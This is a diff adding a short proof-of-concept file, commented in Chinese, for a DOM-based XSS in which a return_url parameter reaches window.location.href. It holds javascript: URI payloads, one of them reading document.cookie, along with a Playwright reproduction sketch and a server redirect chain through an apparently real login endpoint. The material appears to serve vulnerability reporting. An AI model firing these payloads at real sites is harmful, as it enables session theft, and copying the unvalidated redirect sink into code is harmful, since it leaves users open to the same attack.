@@ -1,0 +1,17 @@
+// 页面源码典型 sink
+const returnUrl = urlParams.get('return_url') || '/';
+$('#redirectButton').click(function () { window.location.href = returnUrl; });
+
+// 实测 payload（无弹窗副作用）
+javascript:document.title='PAXJS';void(0)
+
+// 证明可读会话材料
+javascript:document.title=encodeURIComponent(document.cookie);void(0)
+
+// Playwright 复现骨架
+// await page.goto(URL_WITH_PAYLOAD); await page.locator('#redirectButton').click();
+// const title = await page.title();  // 期望含 payload 结果
+
+// 服务端反射链（投递）
+// GET /ThirdAction/FB.ashx?code=FAKE&state=&siteflag=272&returnurl=javascript:...
+// -> 302 Location: /V3/third_login_fail.html?...return_url=javascript%3A...
